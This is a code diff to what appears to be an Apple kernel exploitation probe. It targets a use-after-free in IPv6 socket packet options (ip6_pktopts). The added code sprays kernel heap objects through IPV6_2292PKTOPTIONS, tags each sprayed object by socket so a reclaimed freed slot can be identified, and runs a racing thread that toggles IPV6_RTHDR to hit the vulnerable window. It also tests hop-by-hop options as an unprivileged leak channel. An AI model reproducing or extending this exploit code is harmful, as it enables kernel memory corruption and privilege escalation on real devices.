@@ -891,6 +891,10 @@ static atomic_int g_closer_stop;
 #ifndef IPV6_RECVRTHDR
 #define IPV6_RECVRTHDR 38
 #endif
+#ifndef IPV6_RECVHOPOPTS
+#define IPV6_RECVHOPOPTS 39
+#endif
+#define SND_IPV6_HOPOPTS 49
 #define SND_IPV6_RTHDR 51
 #ifndef SND_IPV6_2292PKTOPTIONS
 #define SND_IPV6_2292PKTOPTIONS 25
@@ -903,19 +907,32 @@ static uint8_t g_spray_opts[40];
 static atomic_int g_spray_ok;
 static atomic_uint_fast64_t g_c2_ns;
 /* IPv6 single-syscall spray for smode==2: one IPV6_2292PKTOPTIONS setsockopt
- * carries cmsgs TCLASS=77 + PKTINFO(::1, ifindex 0) + RTHDR(type0, segleft=1,
- * ::1). ip6_pcbopts() allocates struct ip6_pktopts and ip6_setpktopts() fills
- * all fields in the same syscall. */
+ * carries cmsgs TCLASS=(100+pool fd) + PKTINFO(::1, ifindex 0) + RTHDR(type0,
+ * segleft=1, ::1). ip6_pcbopts() allocates struct ip6_pktopts and
+ * ip6_setpktopts() fills all fields in the same syscall. The per-fd TCLASS lets
+ * the receiver tell which pool socket's opt reclaimed the victim slot. */
+#define SND_SPRAY_TC_BASE 100
 static uint8_t g_spray6_ctl[256];
+static uint8_t g_spray6_tc_off;
 static socklen_t g_spray6_ctl_len;
 static atomic_int g_spray6_ok;
+static uint8_t g_flip_rth[24];
+/* RTHDR flip race: closer sets g_flip_req=seq right after the pool spray; the
+ * flipper thread toggles IPV6_RTHDR (clear len=0 -> set len=24) on the pool
+ * socket(s) until main sets g_flip_stop=seq at the end of the round. Goal:
+ * provider reads rthdr==NULL at MAKE_EXTHDR (no exthdrs, no EINVAL drop) and
+ * rthdr!=NULL at the route check (ro=&opt->ip6po_route, embedded route). */
+static atomic_int g_flip_req;
+static atomic_int g_flip_stop;
+static atomic_int g_flip_quiesce;
+static atomic_int g_flip_winner_fd; /* -1 until a delivered HIT tells the pool fd */
 
 static int snd_build_spray6_ctl(void) {
     size_t need = CMSG_SPACE(sizeof(int)) + CMSG_SPACE(sizeof(struct in6_pktinfo)) +
                   CMSG_SPACE(24);
     if (need > sizeof g_spray6_ctl) return -1;
     memset(g_spray6_ctl, 0, sizeof g_spray6_ctl);
-    int tc = 77;
+    int tc = SND_SPRAY_TC_BASE;
     struct in6_pktinfo pi;
     memset(&pi, 0, sizeof pi);
     pi.ipi6_addr = in6addr_loopback;
@@ -933,6 +950,7 @@ static int snd_build_spray6_ctl(void) {
     cm->cmsg_level = IPPROTO_IPV6;
     cm->cmsg_type = IPV6_TCLASS;
     memcpy(CMSG_DATA(cm), &tc, sizeof(int));
+    g_spray6_tc_off = (uint8_t)((const uint8_t *)CMSG_DATA(cm) - g_spray6_ctl);
     o += CMSG_SPACE(sizeof(int));
     cm = (struct cmsghdr *)(void *)(g_spray6_ctl + o);
     cm->cmsg_len = CMSG_LEN(sizeof(struct in6_pktinfo));
@@ -945,9 +963,74 @@ static int snd_build_spray6_ctl(void) {
     cm->cmsg_level = IPPROTO_IPV6;
     cm->cmsg_type = SND_IPV6_RTHDR;
     memcpy(CMSG_DATA(cm), rth, 24);
+    memcpy(g_flip_rth, rth, sizeof g_flip_rth);
     o += CMSG_SPACE(24);
     g_spray6_ctl_len = (socklen_t)o;
     return 0;
+}
+
+static void *snd_flipper_thread(void *arg) {
+    (void)arg;
+#if defined(__APPLE__)
+    pthread_set_qos_class_self_np(QOS_CLASS_USER_INTERACTIVE, 0);
+#endif
+    int seen = 0;
+    for (;;) {
+        int req;
+        for (;;) {
+            req = atomic_load_explicit(&g_flip_req, memory_order_acquire);
+            if (req != seen) break;
+            if (atomic_load_explicit(&g_closer_stop, memory_order_relaxed)) return NULL;
+            snd_pause();
+        }
+        seen = req;
+        int pass = 0;
+        while (atomic_load_explicit(&g_flip_stop, memory_order_acquire) != req) {
+            int n = atomic_load_explicit(&g_pool_n, memory_order_relaxed);
+            if (n > SND_POOL_N) n = SND_POOL_N;
+            int winner = atomic_load_explicit(&g_flip_winner_fd, memory_order_relaxed);
+            if (winner >= 0 && winner < n && (pass & 3) != 3) {
+                /* 3 of 4 passes: tight clear/set toggle on the pool fd whose
+                 * TCLASS was observed in a delivered record1 (fast cycle). */
+                int fd = g_pool_fds[winner];
+                if (fd >= 0) {
+                    for (int k = 0; k < 4; k++) {
+                        (void)setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR, NULL, 0);
+                        (void)setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR,
+                                         g_flip_rth, (socklen_t)sizeof g_flip_rth);
+                        if (atomic_load_explicit(&g_flip_stop, memory_order_acquire) == req) break;
+                    }
+                }
+            } else {
+                /* Discovery / fallback: clear all pool fds, then set all.
+                 * Every pool opt is NULL (rthdr) during the clear->set window. */
+                int rc0 = 0, re0 = 0, rs0 = 0, se0 = 0;
+                for (int i = 0; i < n; i++) {
+                    int fd = g_pool_fds[i];
+                    if (fd >= 0) {
+                        errno = 0;
+                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR, NULL, 0);
+                        if (i == 0) { rc0 = r; re0 = (r == 0) ? 0 : errno; }
+                    }
+                }
+                for (int i = 0; i < n; i++) {
+                    int fd = g_pool_fds[i];
+                    if (fd >= 0) {
+                        errno = 0;
+                        int r = setsockopt(fd, IPPROTO_IPV6, SND_IPV6_RTHDR,
+                                           g_flip_rth, (socklen_t)sizeof g_flip_rth);
+                        if (i == 0) { rs0 = r; se0 = (r == 0) ? 0 : errno; }
+                    }
+                }
+                if (pass == 0) {
+                    [[ProbeLog shared] log:@"snduafR6: flipper fd0 clear_ret=%d errno=%d set_ret=%d errno=%d n=%d",
+                        rc0, re0, rs0, se0, n];
+                }
+            }
+            pass++;
+        }
+        atomic_store_explicit(&g_flip_quiesce, req, memory_order_release);
+    }
 }
 
 static void *snd_closer_thread(void *arg) {
@@ -986,24 +1069,26 @@ static void *snd_closer_thread(void *arg) {
             if (smode == 2) {
                 /* IPv6 pool: one IPV6_2292PKTOPTIONS cmsg-buffer setsockopt
                  * allocates struct ip6_pktopts via ip6_pcbopts and fills
-                 * TCLASS=77 + PKTINFO + RTHDR in the same syscall. Pool sockets
-                 * must be reset to in6p_outputopts==NULL before each round
-                 * (see snd_pool6_reset). */
+                 * TCLASS=(100+fd) + PKTINFO + RTHDR in the same syscall. Pool
+                 * sockets must be reset to in6p_outputopts==NULL before each
+                 * round (see snd_pool6_reset). */
                 if (atomic_load_explicit(&g_spray6_ok, memory_order_relaxed)) {
+                    int *tcp = (int *)(void *)(g_spray6_ctl + g_spray6_tc_off);
                     for (int i = 0; i < n; i++) {
                         int pfd = g_pool_fds[i];
-                        if (pfd >= 0 &&
-                            setsockopt(pfd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
+                        if (pfd < 0) continue;
+                        *tcp = SND_SPRAY_TC_BASE + i;
+                        if (setsockopt(pfd, IPPROTO_IPV6, SND_IPV6_2292PKTOPTIONS,
                                        g_spray6_ctl, g_spray6_ctl_len) == 0) {
                             ok++;
                         }
                     }
                 } else {
-                    int tc77 = 77;
                     for (int i = 0; i < n; i++) {
                         int pfd = g_pool_fds[i];
+                        int tcv = SND_SPRAY_TC_BASE + i;
                         if (pfd >= 0 &&
-                            setsockopt(pfd, IPPROTO_IPV6, IPV6_TCLASS, &tc77, (socklen_t)sizeof tc77) == 0) {
+                            setsockopt(pfd, IPPROTO_IPV6, IPV6_TCLASS, &tcv, (socklen_t)sizeof tcv) == 0) {
                             ok++;
                         }
                     }
@@ -1019,6 +1104,10 @@ static void *snd_closer_thread(void *arg) {
             }
             atomic_store_explicit(&g_spray_ok, ok, memory_order_relaxed);
             atomic_store_explicit(&g_c2_ns, snd_now_ns(), memory_order_relaxed);
+            if (smode == 2) {
+                /* Wake the RTHDR flipper thread now that the pool opts exist. */
+                atomic_store_explicit(&g_flip_req, req, memory_order_release);
+            }
         }
         atomic_store_explicit(&g_closer_done, req, memory_order_release);
     }
@@ -2018,8 +2107,12 @@ struct snd_rx6count {
     int total, rec1, rec2, other;
     int rec1_h55, rec1_h77, rec1_hother;
     /* tclass categories: 42 = original opt (ip6po_tclass=0x2A);
-     * 77 = pool-reclaimed opt (ip6po_tclass=77); other = cleared/stale. */
+     * 77 = legacy pool opt (ip6po_tclass=77); 100..115 = pool-reclaimed opt
+     * whose TCLASS encodes the pool fd index (SND_SPRAY_TC_BASE+fd);
+     * other = cleared/stale. */
     int rec1_t42, rec1_t77, rec1_tother;
+    int rec1_tpool, rec1_tpool_val;
+    int rec1_pool_idx[4], rec1_pool_n;
     int rec2_t42, rec2_t77, rec2_tother;
     int rec2_hlim, rec2_tclass;
     int oth_h[8], oth_t[8], oth_n;
@@ -2029,6 +2122,8 @@ struct snd_rx6count {
     int rec1_rthdr, rec2_rthdr;
     int r1_rth_len, r1_rth_h[4];
     int r2_rth_len, r2_rth_h[4];
+    /* hop-by-hop cmsg (IPV6_RECVHOPOPTS; privileged-gated in ip6_ctloutput) */
+    int rec1_hbhcmsg;
 };
 
 static int snd_pool6_reset(void) {
@@ -2071,7 +2166,7 @@ static void snd_rx6_drain(int rx, struct snd_rx6count *c) {
         ssize_t n = recvmsg(rx, &mh, MSG_DONTWAIT);
         if (n < 0) break;
         c->total++;
-        int hlim = -1, tclass = -1, rthlen = -1;
+        int hlim = -1, tclass = -1, rthlen = -1, hbhseen = 0;
         int rthb[4] = {0};
         for (struct cmsghdr *cm = CMSG_FIRSTHDR(&mh); cm != NULL; cm = CMSG_NXTHDR(&mh, cm)) {
             if (cm->cmsg_level != IPPROTO_IPV6) continue;
@@ -2079,6 +2174,8 @@ static void snd_rx6_drain(int rx, struct snd_rx6count *c) {
                 if (cm->cmsg_len >= CMSG_LEN(sizeof(int))) memcpy(&hlim, CMSG_DATA(cm), sizeof(int));
             } else if (cm->cmsg_type == IPV6_TCLASS) {
                 if (cm->cmsg_len >= CMSG_LEN(sizeof(int))) memcpy(&tclass, CMSG_DATA(cm), sizeof(int));
+            } else if (cm->cmsg_type == SND_IPV6_HOPOPTS && cm->cmsg_len >= CMSG_LEN(0)) {
+                hbhseen = 1;
             } else if (cm->cmsg_type == SND_IPV6_RTHDR && cm->cmsg_len >= CMSG_LEN(0)) {
                 rthlen = (int)(cm->cmsg_len - CMSG_LEN(0));
                 size_t cp = (size_t)rthlen < 4 ? (size_t)rthlen : 4;
@@ -2092,10 +2189,17 @@ static void snd_rx6_drain(int rx, struct snd_rx6count *c) {
             else c->rec1_hother++;
             if (tclass == 42) c->rec1_t42++;
             else if (tclass == 77) c->rec1_t77++;
-            else {
+            else if (tclass >= SND_SPRAY_TC_BASE && tclass < SND_SPRAY_TC_BASE + SND_POOL_N) {
+                c->rec1_tpool++;
+                c->rec1_tpool_val = tclass;
+                if (c->rec1_pool_n < 4) {
+                    c->rec1_pool_idx[c->rec1_pool_n++] = tclass - SND_SPRAY_TC_BASE;
+                }
+            } else {
                 c->rec1_tother++;
                 if (c->oth_n < 8) { c->oth_h[c->oth_n] = hlim; c->oth_t[c->oth_n] = tclass; c->oth_n++; }
             }
+            if (hbhseen) c->rec1_hbhcmsg++;
             if (c->s1_n < 4) { c->s1_h[c->s1_n] = hlim; c->s1_t[c->s1_n] = tclass; c->s1_n++; }
             if (rthlen >= 0) {
                 c->rec1_rthdr++;
@@ -2244,6 +2348,49 @@ static void snd_loopback6_rthdr(struct sockaddr_in6 *dst6, uint32_t group, int r
     close(u);
 }
 
+/* Validate whether an unprivileged receiver can get the IPV6_HOPOPTS cmsg
+ * (rx socket had IPV6_RECVHOPOPTS attempted in setup). Sends one loopback
+ * packet with an 8-byte all-Pad1 hop-by-hop header. If rec1_hbhcmsg>0 the
+ * kernel accepted the receive option for uid 501 (leak channel candidate for
+ * an ip6po_hbh sub-buffer UAF); if 0, IN6P_HOPOPTS stayed off (privileged). */
+static void snd_loopback6_hbh(struct sockaddr_in6 *dst6, uint32_t group, int rx,
+                              const char *tag) {
+    struct snd_rx6count c0;
+    snd_rx6_drain(rx, &c0);
+    int u = snd_make_udp6();
+    if (u < 0) {
+        [[ProbeLog shared] log:@"snduafR6: %s socket fail errno=%d", tag, errno];
+        return;
+    }
+    int tc = 0x2A;
+    (void)setsockopt(u, IPPROTO_IPV6, IPV6_TCLASS, &tc, sizeof tc);
+    uint8_t hbh[8];
+    memset(hbh, 0, sizeof hbh);   /* nxt=0, hdr ext len=0 -> 8 bytes, Pad1 opts */
+    errno = 0;
+    int hr = setsockopt(u, IPPROTO_IPV6, SND_IPV6_HOPOPTS, hbh, (socklen_t)sizeof hbh);
+    int he = (hr == 0) ? 0 : errno;
+    [[ProbeLog shared] log:@"snduafR6: %s setsockopt(IPV6_HOPOPTS len=8) -> ret=%d errno=%d(%s)",
+        tag, hr, he, hr == 0 ? "ok" : strerror(he)];
+    if (hr != 0) { close(u); return; }
+    if (snd_attach_group_token(u, group) != 0) {
+        [[ProbeLog shared] log:@"snduafR6: %s token fail errno=%d", tag, errno];
+        close(u);
+        return;
+    }
+    static uint8_t pay1[1024];
+    memset(pay1, 0x41, sizeof pay1);
+    errno = 0;
+    ssize_t sr = sendto(u, pay1, sizeof pay1, 0, (struct sockaddr *)dst6, sizeof *dst6);
+    [[ProbeLog shared] log:@"snduafR6: %s sendto(1024)->%zd errno=%d", tag, sr, errno];
+    usleep(100000);
+    struct snd_rx6count c;
+    snd_rx6_drain(rx, &c);
+    [[ProbeLog shared] log:@"snduafR6: %s rx total=%d rec1=%d t42=%d t77=%d toth=%d hbhcmsg=%d rthseen=%d sample_h=%d sample_t=%d",
+        tag, c.total, c.rec1, c.rec1_t42, c.rec1_t77, c.rec1_tother, c.rec1_hbhcmsg,
+        c.rec1_rthdr, c.s1_n > 0 ? c.s1_h[0] : -1, c.s1_n > 0 ? c.s1_t[0] : -1];
+    close(u);
+}
+
 void ProbeSndReclaim6(void) {
     [[ProbeLog shared] log:@"snduafR6: start"];
     snd_write_last(@"snduafR6: begin");
@@ -2290,6 +2437,10 @@ void ProbeSndReclaim6(void) {
     (void)setsockopt(rx, IPPROTO_IPV6, IPV6_RECVHOPLIMIT, &on, sizeof on);
     (void)setsockopt(rx, IPPROTO_IPV6, IPV6_RECVTCLASS, &on, sizeof on);
     (void)setsockopt(rx, IPPROTO_IPV6, IPV6_RECVRTHDR, &on, sizeof on);
+    errno = 0;
+    int rhbh = setsockopt(rx, IPPROTO_IPV6, IPV6_RECVHOPOPTS, &on, sizeof on);
+    [[ProbeLog shared] log:@"snduafR6: rx setsockopt(IPV6_RECVHOPOPTS) ret=%d errno=%d (0=attempted, cmsg only if unprivileged apply)",
+        rhbh, (rhbh == 0 ? 0 : errno)];
     int rx_rb = 4 << 20;
     (void)setsockopt(rx, SOL_SOCKET, SO_RCVBUF, &rx_rb, sizeof rx_rb);
     int rx_fl = fcntl(rx, F_GETFL, 0);
@@ -2347,6 +2498,8 @@ void ProbeSndReclaim6(void) {
         snd_loopback6_single(&dst6, reactive_unit, rx, "loop6B", 77, 55);
         snd_rx6_drain(rx, &rc0);
         snd_loopback6_rthdr(&dst6, reactive_unit, rx, "loop6R");
+        snd_rx6_drain(rx, &rc0);
+        snd_loopback6_hbh(&dst6, reactive_unit, rx, "loop6H");
         snd_rx6_drain(rx, &rc0);
     }
 
@@ -2408,7 +2561,7 @@ void ProbeSndReclaim6(void) {
     // kalloc_type(struct ip6_pktopts) -- same type/zone as the freed target opt.
     int s6b = snd_build_spray6_ctl();
     atomic_store(&g_spray6_ok, (s6b == 0) ? 1 : 0);
-    [[ProbeLog shared] log:@"snduafR6: spray6 ctl build rc=%d len=%u (TCLASS=77+PKTINFO::1+RTHDR type0 segleft=1 ::1) ok=%d",
+    [[ProbeLog shared] log:@"snduafR6: spray6 ctl build rc=%d len=%u (TCLASS=100+fd +PKTINFO::1+RTHDR type0 segleft=1 ::1) ok=%d",
         s6b, (unsigned)g_spray6_ctl_len, atomic_load(&g_spray6_ok)];
 
     int pool_ok = 0;
@@ -2426,6 +2579,10 @@ void ProbeSndReclaim6(void) {
     atomic_store(&g_closer_req, 0);
     atomic_store(&g_closer_done, 0);
     atomic_store(&g_closer_stop, 0);
+    atomic_store(&g_flip_req, 0);
+    atomic_store(&g_flip_stop, 0);
+    atomic_store(&g_flip_quiesce, 0);
+    atomic_store(&g_flip_winner_fd, -1);
     pthread_t cth;
     if (pthread_create(&cth, NULL, snd_closer_thread, NULL) != 0) {
         [[ProbeLog shared] log:@"snduafR6: pthread_create closer failed"];
@@ -2433,6 +2590,9 @@ void ProbeSndReclaim6(void) {
         close(kfd);
         return;
     }
+    pthread_t fth;
+    int fth_ok = (pthread_create(&fth, NULL, snd_flipper_thread, NULL) == 0);
+    [[ProbeLog shared] log:@"snduafR6: flipper thread %s (clear/set IPV6_RTHDR on pool fds; focus fd once HITPOOL seen)", fth_ok ? "OK" : "FAIL"];
 
     uint64_t lo_us = 0, hi_us = 2000;
     if (flip_n) {
@@ -2460,7 +2620,11 @@ void ProbeSndReclaim6(void) {
     uint64_t rx1_t42 = 0, rx1_t77 = 0, rx1_tother = 0;
     uint64_t rx2_t42 = 0, rx2_t77 = 0, rx2_tother = 0;
     uint64_t rx1_rth = 0, rx2_rth = 0;
+    uint64_t rx1_hpool = 0;
+    uint64_t hpfds[SND_POOL_N];
+    memset(hpfds, 0, sizeof hpfds);
     uint64_t hit77_logged = 0, toth_logged = 0, reset_bad = 0, r2only_logged = 0, rth_logged = 0;
+    uint64_t hitpool_logged = 0;
     double t_start = snd_now_s();
     double t_end = t_start + SND_MAX_SECS;
     double t_last_log = t_start;
@@ -2584,6 +2748,24 @@ void ProbeSndReclaim6(void) {
         rx1_rth += (uint64_t)rc.rec1_rthdr;
         rx2_rth += (uint64_t)rc.rec2_rthdr;
         rxother += (uint64_t)rc.other;
+        rx1_hpool += (uint64_t)rc.rec1_tpool;
+        for (int k = 0; k < rc.rec1_pool_n; k++) {
+            int idx = rc.rec1_pool_idx[k];
+            if (idx >= 0 && idx < SND_POOL_N) hpfds[idx]++;
+        }
+        if (rc.rec1_tpool > 0 && rc.rec1_pool_n > 0) {
+            int w = atomic_load_explicit(&g_flip_winner_fd, memory_order_relaxed);
+            if (w < 0) atomic_store_explicit(&g_flip_winner_fd, rc.rec1_pool_idx[0], memory_order_relaxed);
+            if (hitpool_logged < 40) {
+                hitpool_logged++;
+                [[ProbeLog shared] log:@"snduafR6: HITPOOL round=%llu delay=%.1fus cstart=%+.1f cend=%+.1f send=%.1fus close=%.1fus spray=%.1fus sok=%d r1=%d t42=%d t77=%d tpool=%d toth=%d poolfd=%d ptclass=%d r2=%d s2h=%d s2t=%d hbh=%d r1rth=%d",
+                    rounds, (double)delay_ns / 1000.0,
+                    ((double)tc0 - (double)tsig) / 1000.0, ((double)tc1 - (double)tsig) / 1000.0,
+                    send_us, close_us, spray_us, sok, rc.rec1, rc.rec1_t42, rc.rec1_t77, rc.rec1_tpool,
+                    rc.rec1_tother, rc.rec1_pool_idx[0], rc.rec1_tpool_val,
+                    rc.rec2, rc.rec2_hlim, rc.rec2_tclass, rc.rec1_hbhcmsg, rc.rec1_rthdr];
+            }
+        }
 
         if (rc.rec1 == 0 && rc.rec2 > 0 && r2only_logged < 40) {
             r2only_logged++;
@@ -2634,18 +2816,29 @@ void ProbeSndReclaim6(void) {
                 rc.rec2, rc.rec2_hlim, rc.rec2_tclass];
         }
 
+        /* Stop the RTHDR flipper for this round and wait until it is out of the
+         * pool sockets before the next round resets their options. */
+        if (atomic_load_explicit(&g_flip_req, memory_order_acquire) == myseq) {
+            atomic_store_explicit(&g_flip_stop, myseq, memory_order_release);
+            uint64_t q0 = snd_now_ns();
+            while (atomic_load_explicit(&g_flip_quiesce, memory_order_acquire) != myseq) {
+                if (snd_now_ns() - q0 > 20000000ull) break;
+                snd_pause();
+            }
+        }
+
         rounds++;
         double tn = snd_now_s();
         if (tn - t_last_log >= 1.0) {
             t_last_log = tn;
-            [[ProbeLog shared] log:@"snduafR6: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu rbad=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu t42=%llu t77=%llu toth=%llu rx2=%llu r2t42=%llu r2t77=%llu r2toth=%llu r1rth=%llu r2rth=%llu rxother=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+            [[ProbeLog shared] log:@"snduafR6: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu rbad=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu t42=%llu t77=%llu toth=%llu rx2=%llu r2t42=%llu r2t77=%llu r2toth=%llu r1rth=%llu r2rth=%llu rxother=%llu hpool=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
                 tn - t_start, rounds, token_fail, send_fail, close_err, inside,
                 spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero, reset_bad,
                 rx1, rx1_h55, rx1_h77, rx1_hoth, rx1_t42, rx1_t77, rx1_tother,
-                rx2, rx2_t42, rx2_t77, rx2_tother, rx1_rth, rx2_rth, rxother,
+                rx2, rx2_t42, rx2_t77, rx2_tother, rx1_rth, rx2_rth, rxother, rx1_hpool,
                 cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
-            snd_write_last([NSString stringWithFormat:@"snduafR6: t=%.0fs rounds=%llu rx1=%llu t42=%llu t77=%llu toth=%llu rx2=%llu",
-                tn - t_start, rounds, rx1, rx1_t42, rx1_t77, rx1_tother, rx2]);
+            snd_write_last([NSString stringWithFormat:@"snduafR6: t=%.0fs rounds=%llu rx1=%llu t42=%llu t77=%llu toth=%llu hpool=%llu rx2=%llu",
+                tn - t_start, rounds, rx1, rx1_t42, rx1_t77, rx1_tother, rx1_hpool, rx2]);
         }
     }
 
@@ -2653,12 +2846,27 @@ void ProbeSndReclaim6(void) {
     atomic_store(&g_closer_stop, 1);
     atomic_fetch_add(&g_closer_req, 1);
     pthread_join(cth, NULL);
+    if (fth_ok) {
+        atomic_store(&g_flip_stop, 0x7fffffff);
+        int lastreq = atomic_load_explicit(&g_flip_req, memory_order_acquire);
+        uint64_t q0 = snd_now_ns();
+        while (atomic_load_explicit(&g_flip_quiesce, memory_order_acquire) != lastreq) {
+            /* flipper may have exited early via g_closer_stop; bounded wait */
+            if (snd_now_ns() - q0 > 5000000ull) break;
+            snd_pause();
+        }
+        pthread_join(fth, NULL);
+    }
 
-    [[ProbeLog shared] log:@"snduafR6: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu rbad=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu t42=%llu t77=%llu toth=%llu rx2=%llu r2t42=%llu r2t77=%llu r2toth=%llu r1rth=%llu r2rth=%llu rxother=%llu",
+    [[ProbeLog shared] log:@"snduafR6: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu rbad=%llu rx1=%llu h55=%llu h77=%llu hoth=%llu t42=%llu t77=%llu toth=%llu rx2=%llu r2t42=%llu r2t77=%llu r2toth=%llu r1rth=%llu r2rth=%llu rxother=%llu hpool=%llu",
         rounds, token_fail, send_fail, close_err, inside, stuck,
         spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero, reset_bad,
         rx1, rx1_h55, rx1_h77, rx1_hoth, rx1_t42, rx1_t77, rx1_tother,
-        rx2, rx2_t42, rx2_t77, rx2_tother, rx1_rth, rx2_rth, rxother];
+        rx2, rx2_t42, rx2_t77, rx2_tother, rx1_rth, rx2_rth, rxother, rx1_hpool];
+    [[ProbeLog shared] log:@"snduafR6: hpfds fd0=%llu fd1=%llu fd2=%llu fd3=%llu fd4=%llu fd5=%llu fd6=%llu fd7=%llu fd8=%llu fd9=%llu fd10=%llu fd11=%llu fd12=%llu fd13=%llu fd14=%llu fd15=%llu winner=%d",
+        hpfds[0], hpfds[1], hpfds[2], hpfds[3], hpfds[4], hpfds[5], hpfds[6], hpfds[7],
+        hpfds[8], hpfds[9], hpfds[10], hpfds[11], hpfds[12], hpfds[13], hpfds[14], hpfds[15],
+        atomic_load_explicit(&g_flip_winner_fd, memory_order_relaxed)];
     for (int i = 0; i < nb; i++) {
         struct snd_bstat *st = &bs[i];
         if (!st->n) continue;
